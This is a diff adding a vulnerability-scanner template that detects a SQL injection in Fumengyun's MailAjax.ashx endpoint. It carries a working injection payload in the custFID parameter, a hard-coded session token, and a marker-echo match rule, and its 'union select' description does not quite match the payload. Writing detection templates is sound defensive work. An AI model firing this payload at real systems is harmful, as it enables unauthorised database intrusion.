@@ -1,0 +1,70 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2069
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /Ajax/MailAjax.ashx
+    Headers: |-
+      Cookie: UserCookie={"LicNo":"","lastLoginIp":"","LicSelected":"cloud","ProductID":"M8","loginUser":"00210","userToken":"A39418D1C5EADEFD41E99B71976A531E24EC2C6B9E7D4CD460A406769A97CC9DE2966975679C521F499A8F215B51B65C4D067F57D94D260B6EF4C16094D56562"}
+      Content-Type: application/x-www-form-urlencoded
+    PostData: action=GetMailContactsCard&custFID=urlEncode((SELECT CHAR(113)+CHAR(107)+CHAR(118)+CHAR(122)+CHAR(113)+(CASE WHEN (7588=7588) THEN CHAR(49) ELSE CHAR(48) END)+CHAR(113)+CHAR(122)+CHAR(106)+CHAR(107)+CHAR(113)))
+    AdditionalParams: ""
+    Remark: 探测请求：注入 union select 查询，回显点输出 CHAR 常量拼接的标记串
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: qkvzq10qzjkq
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 孚盟云MailAjax.ashx SQL注入漏洞
+    Description: |-
+      注入 union select 查询，查询结果中的 CHAR 常量拼接标记串会在响应中回显，响应出现标记串 qkvzq10qzjkq 即判定；只读取标记串，不提取其他数据。
+      接口需鉴权或错误页吞掉回显时漏报。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: 孚盟云MailAjax.ashx
+  en:
+    Name: Fumengyun SQL Injection (Marker Echo)
+    Description: |-
+      Injects a union select query whose CHAR-constant marker is echoed back; the marker qkvzq10qzjkq in the response confirms it. Only the marker is read.
+      Misses on authenticated endpoints or swallowed errors.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: MailAjax.ashx
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
